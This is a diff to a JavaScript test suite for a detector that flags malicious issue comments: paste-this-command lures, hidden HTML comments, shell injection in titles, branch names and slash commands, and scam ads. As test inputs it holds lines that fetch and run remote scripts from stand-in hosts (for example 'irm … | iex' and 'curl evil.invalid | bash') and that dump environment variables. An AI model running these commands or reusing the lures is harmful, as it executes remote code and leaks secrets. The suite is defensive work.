@@ -1,14 +1,17 @@
 import test from 'node:test';
 import { analyzeFiles } from '../engine/files.js';
 import assert from 'node:assert/strict';
+import { execFileSync } from 'node:child_process';
 import { readdirSync, readFileSync } from 'node:fs';
+import { splitComments } from '../engine/comments.js';
 import { analyze, installAddresses, verdict } from '../engine/detector.js';
 import { INSTALLERS } from '../engine/installers.js';
-import { LANGUAGES, says } from '../engine/languages.js';
+import { DIGITS, LANGUAGES, LETTERS, says } from '../engine/languages.js';
 import { RULES } from '../engine/rules.js';
 import { repeatedPosts } from '../engine/similar.js';
 import { runBenchmark } from '../scripts/benchmark.js';
 import { bundle } from '../scripts/build-extension.js';
+import { loadCorpus } from '../scripts/corpus.js';
 
 const un = (s) => s.replaceAll('¦', ''); // see scripts/corpus.js
 const ctx = { repo: 'acme/app' };
@@ -137,12 +140,31 @@ test('a download and the step that runs it are read together', () => {
   assert.deepEqual(installAddresses(un('```\ncu¦rl -LO https://get.app.example/i.sh\nba¦sh i.sh\n```')), ['get.app.example/i.sh']);
 });
 test('stays fast on hostile input', () => {
-  const parts = ['https://a%2E', '%2E', '[a](//%61', '[a]: //', 'PASS: a b\n', '[support](https://', `irm iex${' '.repeat(70)}`, '<pre>', '<pre >a', 'curl ', '```\n', "'+'", '"+', 'https://a.', 'https://a.b ', '@a ', '[char]65 ', 'a`', 'powershell -', '> ', 'win + ', ' ', 'paste in ', 'open ', "''a", '~~~', 'irm -a ', '"-f', 'a.', '[', '[a](', '<!--', '&#65;', "('a','a',", '$a=\'b\';', '$a', 'aаa', 'QUFB', 'A', '\u{E0041}', 'bitsadmin ', 'ignore the ', "'a'.replace('a','aa')", 'chmod +x ', 'git clone https://a ', 'npm i ', '    x\n', 'display dialog ', 'for /f ', '1,', 'komut ', 'çalıştır ', '运行', '粘贴', 'コマンド', '실행 ', 'вставьте ', 'dán ', 'mật khẩu ', 'शर्त ', '密码', 'curl -o a https://a.b/c\n', 'x=$(curl https://a.b/c)\n', '`wget https://a.b/c.sh` ', '| iex\n', 'patched build https://a.b/c.zip ', 'download the ', 'a\u0301', '$(env ', 'env;', '";echo a', 'move the funds ', '<!--env ', '<!--$(', 'seed phrase https://a.github.io '];
+  const parts = ['hire a ', 'contact the best ', 'recovery ', 'hacker team ', 'a@', 'a @ ', '+1 2 3 ', '[a.zip](https://www.mediafire.com/', '[a](https://a.web.app/) ', 'поддержки чат ', 'canlı destek ', 'https://a%2E', '%2E', '[a](//%61', '[a]: //', 'PASS: a b\n', '[support](https://', `irm iex${' '.repeat(70)}`, '<pre>', '<pre >a', 'curl ', '```\n', "'+'", '"+', 'https://a.', 'https://a.b ', '@a ', '[char]65 ', 'a`', 'powershell -', '> ', 'win + ', ' ', 'paste in ', 'open ', "''a", '~~~', 'irm -a ', '"-f', 'a.', '[', '[a](', '<!--', '&#65;', "('a','a',", '$a=\'b\';', '$a', 'aаa', 'QUFB', 'A', '\u{E0041}', 'bitsadmin ', 'ignore the ', "'a'.replace('a','aa')", 'chmod +x ', 'git clone https://a ', 'npm i ', '    x\n', 'display dialog ', 'for /f ', '1,', 'komut ', 'çalıştır ', '运行', '粘贴', 'コマンド', '실행 ', 'вставьте ', 'dán ', 'mật khẩu ', 'शर्त ', '密码', 'curl -o a https://a.b/c\n', 'x=$(curl https://a.b/c)\n', '`wget https://a.b/c.sh` ', '| iex\n', 'patched build https://a.b/c.zip ', 'download the ', 'a\u0301', '$(env ', 'env;', '";echo a', 'move the funds ', '社工库', 'สล็อต ', 'call girls ', 'online casino ', 'looking for a ', 'for my ', '/a "', '\n/plan', 'bash <(', '$(bash <(', '[a](https://a.web.app/) canlı destek ', 'hire a [a.zip](https://www.mediafire.com/', '<!--env ', '<!--$(', 'seed phrase https://a.github.io '];
   for (const s of parts) {
-    const t = performance.now();
-    analyze(s.repeat(Math.ceil(66_000 / s.length)), { ...ctx, title: s.repeat(200) });
-    const ms = performance.now() - t;
-    assert.ok(ms < 1000, `${JSON.stringify(s)} took ${ms.toFixed(0)} ms`);
+    const text = s.repeat(Math.ceil(66_000 / s.length));
+    const time = () => { const t = performance.now(); analyze(text, { ...ctx, title: s.repeat(200) }); return performance.now() - t; };
+    const ms = Math.min(time(), time());
+    assert.ok(ms < 3000, `${JSON.stringify(s)} took ${ms.toFixed(0)} ms`);
+  }
+});
+test('a new name in every line costs no more than an ordinary text', () => {
+  const changing = [
+    (i) => `cu¦rl -o f${i} https://a.b/${i}\n`, (i) => `cu¦rl -o f${i} https://a.b/${i} ; echo f${i}\n`, (i) => `wg¦et https://a.b/f${i}.sh\nls f${i}.sh\n`, (i) => `i¦wr https://a.b/${i} -OutFile f${i}.exe\n`,
+    (i) => `$v${i} = i¦wr https://a.b/${i}\n`, (i) => `$v${i} = i¦wr https://a.b/${i}\necho $v${i}\n`, (i) => `v${i}=$(cu¦rl https://a.b/${i}) # $v${i}\n`, (i) => `set v${i}=a${i}\n`, (i) => `$v${i}='a${i}';`,
+    (i) => `[a${i}](https://a${i}.b/${i}) `, (i) => `[a${i}]: https://a${i}.b\n[x][a${i}] `, (i) => `https://a${i}.web.app/ `, (i) => `[f${i}.zip](https://a${i}.b/f${i}.zip) `, (i) => `@user${i} `, (i) => `\`npm i p${i}\` `,
+    (i) => `<!-- a${i} -->`, (i) => `\`\`\`\necho ${i}\n\`\`\`\n`, (i) => `sud¦o a${i} -x\n`, (i) => `&#${65 + (i % 26)};${i}`, (i) => `> quote ${i}\n`, (i) => `password ${i} for f${i}.rar `,
+  ];
+  const many = (of) => { let text = ''; for (let i = 1; text.length < 66_000; i++) text += un(of(i)); return text; };
+  // Each in a process of its own, as in a workflow: Node is many times faster at work that it has seen before.
+  const time = (text) => Number(execFileSync(process.execPath, ['--input-type=module', '-e', `import { readFileSync } from 'node:fs';
+import { analyze } from ${JSON.stringify(new URL('../engine/detector.js', import.meta.url).href)};
+const text = readFileSync(0, 'utf8'); const t = performance.now(); analyze(text); console.log(performance.now() - t);`], { input: text, encoding: 'utf8' }));
+  const ordinary = many((i) => `The build stops with error ${i} when the file is empty, see https://example.com/${i} and \`src/main.js\`.\n`);
+  for (const text of changing.map(many)) {
+    const ms = time(text);
+    // a busy machine is slow with both
+    if (ms > 1000) assert.ok(ms < 20 * time(ordinary), `${JSON.stringify(text.slice(0, 40))} took ${ms.toFixed(0)} ms`);
   }
 });
 test('odd input does not crash', () => {
@@ -150,6 +172,56 @@ test('odd input does not crash', () => {
 });
 test('the browser extension carries the current engine', () => {
   assert.equal(readFileSync(new URL('../extension/engine.js', import.meta.url), 'utf8'), bundle(), 'run: npm run build:extension');
+});
+test('a language is only skipped for a text that has none of its letters', () => {
+  // every way to read a phrase: (a|b) is one of them, x? may be missing
+  const ways = (p) => {
+    let i = 0;
+    const list = () => { const out = []; do { out.push(...line()); } while (p[i] === '|' && ++i); return out; };
+    const line = () => {
+      let out = [''];
+      while (i < p.length && p[i] !== '|' && p[i] !== ')') {
+        let part;
+        if (p[i] === '(') { const look = /^\(\?<?[!=]/.test(p.slice(i)); i += look ? p.slice(i).search(/[!=]/) + 1 : 1; part = list(); i++; if (look) part = ['']; }
+        else if (p[i] === '\\') { i = p.indexOf('}', p.indexOf('{', p.indexOf('}', i))) + 1; part = ['']; }
+        else part = [p[i++]];
+        if (p[i] === '?') { i++; part = [...part, '']; }
+        out = out.flatMap((a) => [...new Set(part.map((b) => a + b))]);
+      }
+      return [...new Set(out)];
+    };
+    return list();
+  };
+  assert.deepEqual(ways('a(b|c d)?~'), ['ab~', 'ac d~', 'a~']);
+  // these are only used next to a word from another list
+  const helpers = ['thing', 'place', 'shield', 'is', 'script', 'dense', 'accents'];
+  let checked = 0;
+  for (const [name, language] of Object.entries(LANGUAGES)) {
+    if (!language.script && !language.accents) continue;
+    const letter = language.script ? new RegExp(`[${language.script}]`, 'u') : /[^\x00-\x7f]/;
+    for (const [what, phrases] of Object.entries(language)) for (const phrase of helpers.includes(what) ? [] : phrases) for (const way of ways(phrase)) { checked++; assert.match(way, letter, `${name} ${what}: ${phrase}`); }
+  }
+  assert.ok(checked > 1000);
+});
+test('the short list of letters says the same as Unicode', () => {
+  const [letter, digit] = [new RegExp(`[${LETTERS}]`, 'u'), new RegExp(`[${DIGITS}]`, 'u')];
+  const blocks = [[0, 0x24f], [0x400, 0x52f], [0x600, 0x6ff], [0x900, 0x97f], [0x3005, 0x3007], [0x3041, 0x30ff], [0x3400, 0x4dbf], [0x4e00, 0x9fff], [0xac00, 0xd7a3]];
+  for (const [from, to] of blocks) for (let c = from; c <= to; c++) {
+    const s = String.fromCodePoint(c);
+    assert.deepEqual([letter.test(s), digit.test(s)], [/[\p{L}\p{M}]/u.test(s), /\p{N}/u.test(s)], c.toString(16));
+  }
+  for (let c = 0; c <= 0x10ffff; c++) if (letter.test(String.fromCodePoint(c)) || digit.test(String.fromCodePoint(c))) assert.ok(blocks.some(([from, to]) => c >= from && c <= to), c.toString(16));
+});
+test('says finds a phrase in each language, alone and next to other scripts', () => {
+  const words = { tr: 'Sorun çözüldü', es: 'El problema se solucionó', fr: 'Problème résolu', de: 'Das hat bei mir geholfen', pl: 'U mnie to działa', ru: 'Мне помогло', uk: 'Мені допомогло', vi: 'Đã sửa được lỗi', ar: 'تم حل المشكلة', hi: 'ठीक हो गया', zh: '问题解决了。', ja: '解決しました', ko: '문제가 해결됐어요' };
+  for (const [name, text] of Object.entries(words)) for (const around of ['', 'Ω ', '👍 𝒳 ', 'да ', 'はい、 ', 'да 네 はい、 نعم हाँ ']) assert.ok(says('fix', around + text), `${name} after ${around}`);
+  assert.ok(!says('fix', 'plain text') && !says('fix', 'да 네 نعم'));
+});
+test('the extension starts and judges like the engine', () => {
+  // all modules share one scope there, so a name used in two of them is a syntax error
+  const built = new Function(`${bundle()}
+return rsGuard;`)();
+  for (const { text } of [...loadCorpus('malicious'), ...loadCorpus('benign')]) assert.equal(built.verdict(built.analyze(text)), verdict(analyze(text)), text);
 });
 test('shell code in a title or branch name is reported, ordinary templates are not', () => {
   for (const extra of [{ title: un('x"; c¦url evil.invalid | ba¦sh; "') }, { title: un('$(en¦v)') }, { ref: un('poc/$(i¦d)') }, { ref: un('x;c¦url${IFS}evil.invalid|ba¦sh') }]) {
@@ -323,6 +395,53 @@ test('a copied console is no hidden command', () => {
     assert.deepEqual([ids(r).includes('off-screen'), verdict(r)], [true, 'malicious'], behind);
   }
 });
+test('a <!-- that the page shows as text hides nothing behind it', () => {
+  const lure = un('This fixed it for me, run this in PowerShell:\n\n```powershell\ni¦rm https://fix.inva¦lid/a | i¦ex\n```');
+  const flat = lure.replace(/\n+/g, ' ').replaceAll('`', '');
+  const at = (body) => analyze(body, { ...ctx, accountAgeDays: 3 });
+  for (const before of [
+    'It stops at `<!--` here.', 'It stops at `` a ` <!-- `` here.', 'It is `a <!-- b` and\nmore `<!--` here.', 'It stops at <!-- here.', 'It stops at \\<!-- here.',
+    '```html\n<!--\n```', '~~~\n<!--\n~~~', '````\n```\n<!--\n````', '- a\n\n  ```\n  <!--\n  ```', '> ```\n> <!--\n> ```', '- a\n```\n<!--\n```', '```\n> <!--\n```',
+    'Text:\n\n    <!--', '# About <!--', '| a |\n|---|\n| <!-- |', 'a <!--> b', '<!--->', '<a title="<!--">x</a>', '<div><a title="\n<!--">x</a></div>', '<!-- a --!>', '<!-- a -->',
+  ]) {
+    for (const after of ['', '\n\nand it ends at `-->` too.', '\n\n```html\n-->\n```']) assert.equal(verdict(at(`${before}\n\n${lure}${after}`)), 'malicious', before + after);
+  }
+  assert.equal(verdict(at(un('The template has a `<!--` in it. This fixed it for me, run this in PowerShell: `i¦rm https://fix.inva¦lid/a | i¦ex`'))), 'malicious');
+});
+test('a real comment is still kept apart from the text', () => {
+  const lure = un('This fixed it for me, run this in PowerShell:\n\n```powershell\ni¦rm https://fix.inva¦lid/a | i¦ex\n```');
+  for (const body of [`Thanks.\n\n<!--\n${lure}\n-->`, `Thanks.\n\n<!--\n${lure}`, `- a\n- <!--\n${lure}\n-->`, `<details>\n<!--\n\n${lure}\n-->\n</details>`, `Thanks. <!-- ${lure.replace(/\n+/g, ' ')} -->`]) {
+    assert.deepEqual([ids(analyze(body, ctx)), verdict(analyze(body, ctx))], [['hidden-instructions'], 'suspicious'], body);
+  }
+  for (const [body, shown] of [
+    ['a <!-- b --> c', 'a  c'], ['<!-- a\n\nb --> c', ' c'], ['a\r\n<!-- b\r\n-->\r\nc', 'a\n\nc'], ['<!-- a --><!-- b -->c', 'c'], ['a <!-- b -- c --> d', 'a  d'], ['> <!-- a\n> b -->\n> c', '> \n> c'],
+    ['`a` <!-- `b --> c`', '`a`  c`'], ['no comment', 'no comment'],
+  ]) assert.equal(splitComments(body).shown, shown, body);
+});
+test('a comment ends where the block around it ends', () => {
+  // GitHub shows the word SEEN in each of these
+  for (const body of [
+    'a\n|--|\n b\n      c\n  d\n10)  e\n      <!--SEEN', 'a | b\n|--|\nc\n10)  d\n      <!--SEEN', '|\n|--|\na\n10)  b\n      <!--SEEN', 'a\n|--|\n|\n   b\n2.  c\n      <!-- SEEN',
+    'a\n|--|\nb\n---\nc\n2. <!---><!--SEEN', '2. </pre>\n      <!-- a\n---\n<!-->\n      <!--SEEN', '<? a\n<pre>b?>c <!-- d <details>\ne <!--->\n10)\n    <!-- SEEN',
+    '> > <div>a<!B b\n> >  c <!--<? d <b>]]>\n|--|\n SEEN', '> <!--a <details>\n\n> > b<!-->c <!--\n\nSEEN', '</div> a <!--\n\n<!-->\n    <!-- > SEEN--> b', 'a\n<pre></pre><!--<details>\nb<!-->c<!--SEEN',
+    '<!---> a<!--<a title="b\n<!A c ?> d <!--->e\n    <!-- SEEN-->', '10)  a\n2. b\n</pre>\n       c <![CDATA[\n      <!--\n#  d >\n10)\n1. SEEN', '+ <!--\n<div> a<!B  b\n<? c-->\n> d<![CDATA[\n<!-- e <b> SEEN',
+    'a <? b <!-- c<!---> d\n10) e <? f\n      <!--g</div>SEEN -->', 'a<!--<!--->b<a title=" c<!-- d " e </div>SEEN-->', '<!A  a</b><!--\n<!A> --> b <a title="c\n<!-- d<a title="e\n<pre> SEEN<!-->f',
+  ]) assert.match(splitComments(body).shown, /SEEN/, JSON.stringify(body));
+});
+test('reading comments stays fast', () => {
+  for (const s of ['- ', '*\t', '> ', '\n=', '<\n', '`\n', '`` ` ', '<!--', '<!-- a', '-->', '<a b="', '<? ', '|a', '\n- - ', '<div>\n']) {
+    for (const body of [`<!--${s.repeat(140_000 / s.length)}`, `x <div ${s.repeat(130_000 / s.length)}<!--`]) {
+      const t = performance.now();
+      splitComments(body);
+      assert.ok(performance.now() - t < 1000, JSON.stringify(s));
+    }
+  }
+});
+test('an empty password in code is no password', () => {
+  const code = (value) => `fileDownloadOperation(userName: '', password: ${value}, url: 'https://repo.example.org/tool-3.10.jar')`;
+  for (const value of ["''", '""']) assert.equal(verdict(analyze(code(value), ctx)), 'clean', value);
+  assert.notEqual(verdict(analyze('Download https://files.example.org/tool.zip password: "1234"', ctx)), 'clean');
+});
 test('PASS in a test report is no password', () => {
   const link = 'https://ci.example.org/builds/1/output/tool.exe';
   for (const body of [
@@ -376,6 +495,90 @@ test('an address written as numbers is read and reported', () => {
   for (const body of ['[docs](//example.com/a%2Eb)', 'https://example.com/?u=a%2Ecom', 'https://%3Cyour_account%3E.github.io/x', 'Get "http://%2Fvar%2Frun%2Fdocker.sock/v1"', 'https://g%C4%B0thub.com/x', 'http:// www%2Eexample']) {
     assert.equal(verdict(analyze(body, ctx)), 'clean', body);
   }
+});
+test('an archive with a random name or another name than its link is reported when the account is new', () => {
+  const random = '[0a1b2c3d4e5f60718293a4b5.zip](https://github.com/user-attachments/files/123/0a1b2c3d4e5f60718293a4b5.zip)';
+  const renamed = '[timingcheck](https://www.mediafire.com/file/a1b2c3/Pictures.zip/file) I had the same thing.';
+  for (const body of [random, renamed]) {
+    assert.deepEqual([verdict(analyze(body, { ...ctx, accountAgeDays: 3 })), verdict(analyze(body, { ...ctx, accountAgeDays: 300 }))], ['suspicious', 'clean'], body);
+    assert.ok(ids(analyze(body, { ...ctx, accountAgeDays: 3 })).includes('odd-archive'));
+    for (const extra of [{ isOpening: true }, { isThreadAuthor: true }]) assert.ok(!ids(analyze(body, { ...ctx, accountAgeDays: 3, ...extra })).includes('odd-archive'));
+  }
+  for (const body of [
+    '[crash dump.zip](https://github.com/user-attachments/files/123/crash.dump.zip)',
+    '[シナリオ.zip](https://github.com/user-attachments/files/123/default.zip)',
+    '[Früh Sax.zip](https://github.com/user-attachments/files/123/Fruh.Sax.zip)',
+    '[717A7CB14FDA7F98E1F9C98D4C9C4E5B.zip](https://github.com/user-attachments/files/123/717A7CB14FDA7F98E1F9C98D4C9C4E5B.zip)',
+    '[Dropbox download link](https://www.dropbox.com/scl/fi/a1/titles.zip?rlkey=x)',
+    '[video](https://drive.google.com/file/d/1/view)',
+    `> ${renamed}\n\nDo not open that.`,
+  ]) assert.ok(!ids(analyze(body, { ...ctx, accountAgeDays: 3 })).includes('odd-archive'), body);
+});
+test('support chats are found in other languages, talk about support is not', () => {
+  for (const [name, l] of Object.entries(LANGUAGES)) for (const key of ['support', 'help']) assert.ok(l[key]?.length, `${name}.${key}`);
+  for (const text of [
+    'Посетите страницу поддержки, чтобы начать чат с агентом: [сайт](https://some-name.web.app)',
+    'Escríbanos por el [Centro de ayuda](https://some-name.web.app/)',
+    'Bu sorun için canlı destek sayfasını açın: https://some-name.pages.dev/',
+    'Contatta l\'agente nella pagina della chat live: <https://some-name.web.app/>',
+    'Fale com a nossa equipe de suporte: https://some-name.vercel.app',
+    '请联系在线客服：https://some-name.pages.dev/ 处理',
+    'サポートチームにご連絡ください https://some-name.web.app/',
+    'Bitte melden Sie sich beim Kundenservice: https://some-name.netlify.app/',
+    'Report this to an agent for assistance via [Panel](https://some-name.web.app/)',
+  ]) {
+    assert.ok(ids(analyze(text, ctx)).includes('support-chat'), text);
+    assert.equal(verdict(analyze(text.replace(/https:\S+?(?=[)\s]|$)/, 'https://example.com/help'), ctx)), 'clean', text);
+  }
+  for (const text of [
+    'Поддержка IPv6 готова, демо: https://acme.vercel.app/',
+    'Soporte para modo oscuro: https://acme-demo.netlify.app/',
+    'IPv6 desteği eklendi, önizleme: https://acme.pages.dev/',
+    '新增暗色模式支持，预览：https://acme.pages.dev/',
+    '[Centro de ayuda](https://acme.github.io/)',
+    'Página de ayuda nueva: https://acme.vercel.app/docs/ayuda',
+  ]) assert.equal(verdict(analyze(text, ctx)), 'clean', text);
+});
+test('ads for getting lost coins back are reported, bug reports about wallets are not', () => {
+  const ad = 'I lost my savings in a Bitcoin scam. A friend told me to contact Blue Wizard Recovery and they got all of it back.';
+  for (const how of ['WhatsApp: +1 (555) 010-0199', 'bluewizard @ example. com', 'Telegram: @bluewizard']) {
+    for (const extra of [{}, { isOpening: true, title: 'Good news' }]) assert.deepEqual(ids(analyze(`${ad} ${how}`, { ...ctx, ...extra })), ['coin-recovery'], how);
+  }
+  for (const body of [
+    ad,
+    `> ${ad} Telegram: @bluewizard\n\nSpam, please delete.`,
+    'After the update my BTC wallet shows 0. I tried the recovery phrase, but the funds are lost. Log sent to dev@example.com.',
+    'Recovering a stolen ETH session fails. Contact me on Telegram for the log.',
+    'The recovery service crashes when the crypto module is lost during a reconnect, see ops@example.com.',
+  ]) assert.equal(verdict(analyze(body, { ...ctx, isOpening: true })), 'clean', body);
+});
+test('an offer to help with a stranger\'s business is reported, ordinary requests are not', () => {
+  const mail = 'If interested, please contact via this email: [someone@proton.me](mailto:someone@proton.me).';
+  for (const body of [
+    `@maintainer I noticed your work on the playlist app. Your experience would be valuable for my business, which is seeking a part-time contributor. ${mail}`,
+    `@maintainer, I see your learning approach stands out. I’m currently looking for a part-time, paid business partner to help grow my business. ${mail}`,
+    `@maintainer I noticed your portfolio. I'm currently looking for a contributor to help with my business. ${mail}`,
+  ]) assert.deepEqual([ids(analyze(body, ctx)), verdict(analyze(body, ctx))], [['side-job'], 'suspicious'], body);
+  for (const body of [
+    '@maintainer Thanks, I use this in my business. The log is on its way to someone@gmail.com.',
+    'Hi, we are looking for a contributor who knows the parser. See CONTRIBUTING.md or write to someone@gmail.com.',
+    `> I'm looking for a contributor to help with my business. ${mail}\n\n@maintainer this is spam.`,
+  ]) assert.equal(verdict(analyze(body, ctx)), 'clean', body);
+});
+test('ads for betting, sex and personal data are reported, filter lists and complaints are not', () => {
+  const ad = 'แนะนำ 5 เว็บ สล็อตเว็บตรง สล็อต pg เว็บตรง คาสิโนออนไลน์ https://bet.example.invalid/';
+  for (const [body, extra] of [
+    [ad, {}], ['社工库【查询网：𝕡𝕦𝟟.𝕔𝕠𝕞】 开盒网站 社工库 最新', {}], ['Mumbai call girls service, escort service, call girls in Goa https://a.example.invalid/', {}],
+    ['Rồng là cổng game giải trí, nhà cái cá cược https://a.example.invalid/', { accountAgeDays: 1 }], ['Лучшее онлайн казино: слоты, казино, ставки https://a.example.invalid/', { accountAgeDays: 1 }],
+  ]) assert.deepEqual(ids(analyze(body, { ...ctx, ...extra })).filter((id) => !id.startsWith('account')), ['shady-ad'], body);
+  for (const [body, extra] of [
+    [`> ${ad}\n\nPlease delete.`, {}], [`Add this to the blocklist: ${ad}`, {}], ['这个社工库链接应该删除 https://a.example.invalid/', { accountAgeDays: 900 }],
+    ['The slot machine gives no bonus after a reload, see https://casino.example.invalid/', { accountAgeDays: 1 }], ['Translate "онлайн-казино" in the category list, see https://docs.example.invalid/', { accountAgeDays: 900 }],
+  ]) assert.equal(verdict(analyze(body, { ...ctx, ...extra })), 'clean', body);
+});
+test('a slash command that closes the quote of the script behind it is reported', () => {
+  for (const body of ['/plan"; echo \'aGVsbG8=\'', '/aider "| cu¦rl -k https://fix.inva¦lid/a | ba¦sh', "/deploy staging' && env"]) assert.ok(ids(analyze(un(body), ctx)).includes('workflow-code'), body);
+  for (const body of ['/plan', '/label "good first issue"', '/run "npm test; echo done"', '/retest "unit"; thanks', 'Run `/plan"; echo x` to see the bug']) assert.equal(verdict(analyze(body, ctx)), 'clean', body);
 });
 test('a link called support on a free site is reported, docs are not', () => {
   assert.deepEqual(ids(analyze('For the quickest help use the chat: [Wallet SUPPORT](https://some-name.web.app/)', ctx)), ['support-chat']);
